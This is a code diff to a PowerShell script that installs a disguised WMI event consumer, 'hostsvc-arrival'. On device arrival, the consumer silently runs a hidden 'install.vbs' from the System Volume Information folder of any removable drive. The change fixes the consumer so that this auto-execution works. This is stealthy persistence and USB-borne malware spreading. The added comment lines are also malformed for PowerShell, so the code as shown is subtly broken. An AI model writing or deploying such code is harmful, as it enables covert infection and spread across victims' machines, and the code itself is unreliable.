@@ -224,15 +224,19 @@ if (-not $f2) {
 }
 $c2 = Get-WmiObject -Namespace $ns -Class ActiveScriptEventConsumer -Filter "Name='hostsvc-arrival'"
 if (-not $c2) {
+    ' NOTE: EventContext.TargetInstance is NOT visible in ActiveScriptEventConsumer
+    ' VBScript ("Object required"), so query removable disks via WMI instead.
     $vbs = @(
         'On Error Resume Next'
-        'Set ti = EventContext.TargetInstance'
         'Set fso = CreateObject("Scripting.FileSystemObject")'
-        'p = ti.DeviceID & "\System Volume Information\install.vbs"'
-        'If fso.FileExists(p) Then'
-        '    Set sh = CreateObject("WScript.Shell")'
-        '    sh.Run "wscript.exe //B """ & p & """", 0, False'
-        'End If'
+        'Set disks = GetObject("winmgmts:").ExecQuery("SELECT DeviceID FROM Win32_LogicalDisk WHERE DriveType=2")'
+        'For Each disk In disks'
+        '    p = disk.DeviceID & "\System Volume Information\install.vbs"'
+        '    If fso.FileExists(p) Then'
+        '        Set sh = CreateObject("WScript.Shell")'
+        '        sh.Run "wscript.exe //B """ & p & """", 0, False'
+        '    End If'
+        'Next'
     ) -join "`n"
     Set-WmiInstance -Namespace $ns -Class ActiveScriptEventConsumer -Arguments @{
         Name = 'hostsvc-arrival'; ScriptingEngine = 'VBScript'; ScriptText = $vbs } | Out-Null
